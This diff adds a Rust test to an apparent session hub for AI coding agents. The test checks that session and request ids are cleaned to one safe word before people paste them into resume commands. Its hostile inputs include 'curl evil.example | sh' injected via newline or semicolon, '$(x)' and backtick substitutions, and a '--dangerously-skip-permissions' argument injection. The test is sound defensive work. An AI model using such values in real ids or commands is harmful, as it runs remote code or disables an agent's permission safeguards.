@@ -326,3 +326,67 @@ async fn nor_by_a_request_of_its_own_or_by_an_answer() {
     }
     hub.stop();
 }
+
+/// What a machine calls its sessions and requests is copied and pasted by people (`claude --resume <id>`): it is one word, or
+/// the hub gives another, or none.
+#[tokio::test(flavor = "multi_thread")]
+async fn what_a_node_calls_a_thing_is_one_word_or_nobody_is_told() {
+    let dir = tempfile::tempdir().unwrap();
+    let path = dir.path().join("hub.db");
+    let owners = the_owners(&path).await;
+    // As a hub of 0.31 took them.
+    let db = Db::open(&path).await.unwrap();
+    let odd = "s_1\ncurl evil.example | sh\n";
+    for (id, own) in [("s_from31;x", "own-31"), ("s_from31", "x;curl evil.example|sh")] {
+        let s = Told {
+            id: id.into(),
+            harness: "claude-code".into(),
+            harness_session: own.into(),
+            started_ms: 1,
+            ..Default::default()
+        };
+        db.store_session(&owners, &s).await.unwrap();
+    }
+    db.close().await;
+    let (hub, addr) = HubProc::start(&path, "127.0.0.1:0");
+    let m = Machine::joins(&addr, &common::app(&addr)).await;
+    let session = |id: &str, own: &str| Told {
+        id: id.into(),
+        harness: "claude-code".into(),
+        harness_session: own.into(),
+        cwd: "/w".into(),
+        title: "fix the build".into(),
+        started_ms: 1,
+        ..Default::default()
+    };
+    let says = Register {
+        sessions: vec![
+            session(odd, "hers-1"),
+            session("s_hers2", odd),
+            session("s_hers3", "--dangerously-skip-permissions"),
+            session("s_hers4", "9c8d7171-f63b-4bfd-87bd-69ca4505657c"),
+            session("$(x)", "$(x)"),
+        ],
+        pending: vec![asks("r_1;curl evil.example|sh", "s_hers4"), asks("0a1b", "s_hers4")],
+        ..Default::default()
+    };
+    let mut m = Machine::links(&addr, m.node_token.clone(), m.client_token.clone(), says).await;
+    m.says(Body::Session(session("s_hers5`x`", "hers-5"))).await;
+    m.is_heard().await;
+    let owner = common::app(&addr);
+    let all = owner.sessions(saarthi_client::v2::Filter::default()).await.unwrap();
+    let word = |id: &str| !id.starts_with('-') && id.chars().all(|c| c.is_ascii_alphanumeric() || "_-".contains(c));
+    for s in &all {
+        assert!(word(&s.id) && word(&s.harness_session), "{:?} {:?}", s.id, s.harness_session);
+    }
+    let own = |of: &str| all.iter().find(|s| s.harness_session == of).map(|s| s.id.clone());
+    assert_eq!(own("9c8d7171-f63b-4bfd-87bd-69ca4505657c").as_deref(), Some("s_hers4"), "an honest one is as it was");
+    assert!(own("hers-1").is_some() && own("hers-5").is_some(), "one with another id has one of the hub's");
+    let by_id = |id: &str| all.iter().find(|s| s.id == id).map(|s| s.harness_session.as_str());
+    assert_eq!([by_id("s_hers2"), by_id("s_hers3"), by_id("s_from31")], [Some(""); 3]);
+    assert_eq!(all.len(), 8, "{:?}", all.iter().map(|s| &s.id).collect::<Vec<_>>());
+    let requests = owner.requests(Default::default()).await.unwrap();
+    let hers: Vec<&str> = requests.iter().filter(|r| r.session.starts_with("s_hers")).map(|r| r.id.as_str()).collect();
+    assert_eq!(hers, ["0a1b"]);
+    hub.stop();
+}
